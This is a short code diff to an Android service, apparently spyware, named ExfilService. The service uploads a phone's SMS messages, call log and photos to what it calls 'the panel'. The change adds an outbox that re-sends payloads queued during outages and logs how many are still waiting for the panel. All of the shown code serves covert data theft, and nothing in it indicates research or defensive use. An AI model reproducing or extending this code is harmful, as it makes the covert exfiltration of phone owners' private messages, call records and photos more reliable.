@@ -94,6 +94,12 @@ class ExfilService : Service() {
         var ok = 0
         var bad = 0
 
+        // anything left over from an outage goes first, oldest payload first
+        try {
+            Outbox.flush(this)
+        } catch (_: Exception) {
+        }
+
         fun step(name: String, block: () -> Int) {
             try {
                 val n = block()
@@ -111,6 +117,10 @@ class ExfilService : Service() {
         step("sms")      { uploadSms() }
         step("calllog")  { uploadCallLog() }
         step("photos")   { PhotoCollector.sync(this) }
+
+        val queued = Outbox.pending(this)
+        if (queued > 0) report.append("queued: $queued waiting for the panel\n")
+        Config.note(this, "outbox", queued.toString())
 
         val t = SimpleDateFormat("HH:mm:ss", Locale.US).format(Date())
         Config.note(this, "last_sync", "$t  ($ok ok, $bad failed)")
